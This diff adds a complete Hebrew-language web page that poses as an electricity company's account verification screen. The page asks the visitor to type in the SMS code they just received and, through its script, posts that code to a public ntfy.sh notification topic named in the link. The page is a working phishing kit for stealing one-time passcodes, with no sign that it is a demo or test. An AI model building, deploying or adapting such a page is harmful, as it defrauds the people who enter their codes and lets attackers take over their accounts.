@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>אימות חשבון חברת חשמל</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: -apple-system, BlinkMacSystemFont, sans-serif; background: #f0f4f8; min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 20px; }
+    .card { background: #fff; border-radius: 20px; padding: 48px 36px 40px; width: 100%; max-width: 420px; box-shadow: 0 8px 32px rgba(0,0,0,0.10); text-align: center; }
+    .icon { width: 72px; height: 72px; background: #fff3cd; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 24px; font-size: 36px; }
+    h1 { font-size: 22px; font-weight: 700; color: #1a1a2e; margin-bottom: 10px; }
+    .subtitle { color: #64748b; font-size: 15px; line-height: 1.6; margin-bottom: 36px; }
+    .otp-input { width: 100%; padding: 18px 16px; font-size: 32px; font-weight: 700; letter-spacing: 14px; text-align: center; border: 2px solid #e2e8f0; border-radius: 14px; outline: none; direction: ltr; color: #1a1a2e; background: #f8fafc; }
+    .otp-input:focus { border-color: #3b82f6; box-shadow: 0 0 0 4px rgba(59,130,246,0.12); background: #fff; }
+    .otp-input.invalid { border-color: #ef4444; }
+    .error-msg { color: #ef4444; font-size: 13px; margin-top: 8px; min-height: 20px; }
+    .btn { width: 100%; padding: 17px; background: #2563eb; color: #fff; border: none; border-radius: 14px; font-size: 17px; font-weight: 600; cursor: pointer; margin-top: 20px; }
+    .btn:hover:not(:disabled) { background: #1d4ed8; }
+    .btn:disabled { background: #94a3b8; cursor: not-allowed; }
+    .status { margin-top: 24px; padding: 16px 20px; border-radius: 12px; font-size: 15px; font-weight: 500; display: none; }
+    .status.success { background: #dcfce7; color: #166534; border: 1px solid #bbf7d0; display: block; }
+    .status.error { background: #fee2e2; color: #991b1b; border: 1px solid #fecaca; display: block; }
+    .status.invalid-link { background: #fef9c3; color: #854d0e; border: 1px solid #fde68a; display: block; }
+    .footer { margin-top: 32px; color: #94a3b8; font-size: 12px; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="icon">&#x26A1;</div>
+    <h1>אימות חברת חשמל</h1>
+    <p class="subtitle" id="subtitle">קיבלת SMS עם קוד אימות מחברת החשמל?<br>הזן את הקוד כאן כדי להמשיך.</p>
+    <div id="form-area">
+      <input type="tel" id="otp" class="otp-input" placeholder="000000" maxlength="6" inputmode="numeric" autocomplete="one-time-code">
+      <div class="error-msg" id="error-msg"></div>
+      <button class="btn" id="submit-btn" onclick="submitOTP()">שלח קוד</button>
+    </div>
+    <div class="status success" id="status-success">הקוד נשלח בהצלחה. תוכל לסגור את הדף.</div>
+    <div class="status error" id="status-error">שגיאה בשליחה — נסה שוב.</div>
+    <div class="status invalid-link" id="status-invalid" style="display:none">הקישור אינו תקין. פנה לשולח.</div>
+    <div class="footer">קוד זה תקף לפרק זמן מוגבל</div>
+  </div>
+  <script>
+    const params = new URLSearchParams(window.location.search);
+    const topic = params.get('topic');
+    if (!topic) {
+      document.getElementById('subtitle').style.display = 'none';
+      document.getElementById('form-area').style.display = 'none';
+      document.getElementById('status-invalid').style.display = 'block';
+    }
+    const inp = document.getElementById('otp');
+    inp.addEventListener('input', function () { this.value = this.value.replace(/\D/g, '').slice(0, 6); });
+    inp.addEventListener('keydown', function (e) { if (e.key === 'Enter') submitOTP(); });
+    async function submitOTP() {
+      const otp = inp.value.trim();
+      if (!/^\d{4,8}$/.test(otp)) { inp.classList.add('invalid'); document.getElementById('error-msg').textContent = 'יש להזין 6 ספרות'; return; }
+      const btn = document.getElementById('submit-btn'); btn.disabled = true; btn.textContent = 'שולח...';
+      try {
+        const r = await fetch('https://ntfy.sh/' + encodeURIComponent(topic), { method: 'POST', headers: { 'Content-Type': 'text/plain' }, body: otp });
+        if (r.ok) { document.getElementById('form-area').style.display='none'; document.getElementById('status-success').style.display='block'; }
+        else throw new Error();
+      } catch(e) { document.getElementById('status-error').style.display='block'; btn.disabled=false; btn.textContent='שלח קוד'; }
+    }
+  </script>
+</body>
+</html>
